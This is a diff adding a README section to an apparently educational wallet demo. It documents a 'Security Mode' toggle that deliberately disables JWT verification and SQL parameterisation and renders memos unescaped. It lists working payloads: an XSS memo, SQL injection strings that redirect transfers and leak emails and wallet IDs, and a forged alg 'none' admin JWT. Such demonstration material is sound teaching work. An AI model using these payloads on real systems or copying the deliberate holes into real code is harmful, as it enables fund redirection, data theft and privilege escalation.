@@ -101,6 +101,100 @@ After it starts:
 - Recreate users in Keycloak (or register from the app).
 - Log into the app once per user and open Wallets to run bootstrap.
 
+# Security Mode (Demo Toggle)
+
+Security Mode is a runtime feature flag that switches core defenses on or off to demonstrate attacks and mitigations.
+
+- Backend state and API
+  - State is managed in `backend/app/security_mode.py` and exposed at `GET /security-mode` and `PUT /security-mode`.
+  - Reading the flag requires authentication; updating requires the `admin` role.
+- Frontend UI
+  - The navbar shows SECURITY ON/OFF. Admins see an Enable/Disable button.
+  - The Send page displays a banner reflecting the current mode and adds a memo preview area for the XSS demo.
+
+### Default and Environment Variables
+
+- `SECURITY_MODE` (default: `true`) initial state at startup.
+- `KEYCLOAK_AUDIENCE` (e.g. `account,wallet-frontend`) accepted audiences/clients for tokens.
+- `KEYCLOAK_ALLOWED_ISSUERS` optional comma-separated list of accepted issuers to handle container/localhost differences.
+
+### Toggling
+
+UI (admin): click SECURITY Enable/Disable in the navbar.
+
+API examples (PowerShell):
+
+```
+$TOKEN = '<admin-access-token>'
+Invoke-RestMethod -Headers @{ Authorization = "Bearer $TOKEN" } \
+  -Uri http://localhost:8000/security-mode
+
+Invoke-RestMethod -Method Put -Headers @{ Authorization = "Bearer $TOKEN" } \
+  -ContentType 'application/json' \
+  -Body '{"enabled": false}' \
+  -Uri http://localhost:8000/security-mode
+```
+
+### Behavior Summary
+
+- OFF (for demos)
+  - JWT verification: signature is not validated; claims are accepted as-is.
+  - Dst Wallet UUID: wallet lookups use raw string SQL (intentionally injectable); currency check relaxed; memo returned unescaped.
+  - Memo: Script execution in the user’s browser via memo field in the Send form; returns memo unchanged as HTML; Send page renders with `dangerouslySetInnerHTML`
+- ON (defended)
+  - JWT: RS/ES signature verification via JWKS; issuer and audience enforced.
+  - Dst Wallet UUID: UUID validation + parameterized queries; currency must match; memo escaped.
+  - Memo: Conditional escape controlled by `secure_mode` and escape memo server-side
+
+### Demo: Proof-of-Concept Payloads (Security Mode OFF)
+
+1) XSS via Send memo (renders immediately on Send page):
+
+```
+<img src=x onerror="alert('wallet demo')">
+```
+
+2) SQLi to redirect transfer (forces destination to an arbitrary wallet):
+
+```
+abc' UNION SELECT id, currency FROM wallet WHERE 'a'='a --
+```
+
+3) SQLi to exfiltrate data via error message (emails):
+
+```
+abc' UNION SELECT (string_agg(u.id::text || ':' || u.email, ', '))::uuid, 'SGD' FROM app_user u --
+```
+
+4) SQLi to list wallet IDs via error message:
+
+```
+abc' UNION SELECT (string_agg(w.id::text, ', '))::uuid, 'SGD' FROM wallet w --
+```
+
+5) Forged JWT (privilege escalation when OFF):
+
+- Construct alg “none” token with `admin` role:
+
+```
+header:  {"alg":"none","typ":"JWT"}
+payload: {"sub":"11111111-1111-1111-1111-111111111111","preferred_username":"evil","realm_access":{"roles":["admin"]}}
+token:   base64url(header).base64url(payload).
+```
+
+Use as `Authorization: Bearer <token>` to access admin endpoints during the demo.
+
+```
+/admin/ping
+/admin/dashboard
+```
+
+### Notes
+
+- Re-enable Security Mode when finished to restore defenses.
+- The API helper in the frontend surfaces database error details to make exfiltration demos visible in the UI error panel.
+- All of these payloads are intentionally effective only with Security Mode OFF; in ON mode they are blocked by validation and parameterized queries.
+
 # Troubleshooting
 
 1) Start Docker Desktop + Linux engine
